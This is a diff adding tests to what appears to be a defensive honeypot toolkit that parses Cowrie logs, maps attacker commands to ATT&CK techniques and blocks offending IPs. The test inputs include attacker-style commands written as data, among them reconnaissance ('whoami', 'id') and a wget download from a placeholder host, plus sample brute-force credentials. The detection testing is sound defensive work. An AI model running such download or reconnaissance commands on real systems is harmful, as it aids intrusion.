@@ -108,3 +108,33 @@ def test_ips_apply_reasserts_old_blocks(tmp_path, monkeypatch):
     saved = json.loads(state.read_text())
     assert calls[0] == "198.51.100.250"          # old block re-applied after a reboot
     assert len(saved) > 1 and "198.51.100.250" in saved
+
+
+def test_attack_rules_avoid_false_positives():
+    def ids(*cmds):
+        row = {"failed_logins": 0, "successful_login": False, "commands": list(cmds)}
+        return ioc_extractor.techniques_for_session(row)
+    assert "T1033" in ids("whoami")
+    assert "T1033" in ids("cd /tmp; id")
+    assert "T1033" not in ids("wget http://192.0.2.1/w -O w", "docker ps --id")
+    assert "T1105" in ids("wget http://192.0.2.1/x")
+
+
+def test_ips_skips_ipv6_and_bad_whitelist_lines(tmp_path):
+    wl = tmp_path / "wl.txt"
+    wl.write_text("not-an-ip\n203.0.113.99/32  # me\n")
+    nets = ips_blocker.load_whitelist(wl)
+    assert [str(n) for n in nets] == ["203.0.113.99/32"]
+    events = [ev("cowrie.login.failed", session="v6", ip="2001:db8::1", username="root", password=str(i)) for i in range(9)]
+    sessions = log_parser.build_sessions(log_parser.read_events([write_events(tmp_path, events)]))
+    assert ips_blocker.select_offenders(sessions, 5, nets) == {}
+
+
+def test_credentials_kept_in_time_order(tmp_path):
+    path = write_events(tmp_path, [
+        ev("cowrie.login.failed", t="2026-01-01T00:00:01+00:00", username="root", password="a"),
+        ev("cowrie.login.success", t="2026-01-01T00:00:02+00:00", username="admin", password="admin"),
+        ev("cowrie.login.failed", t="2026-01-01T00:00:03+00:00", username="root", password="b"),
+    ])
+    s = log_parser.build_sessions(log_parser.read_events([path]))
+    assert s["credentials"].iloc[0] == ["root:a", "admin:admin", "root:b"]
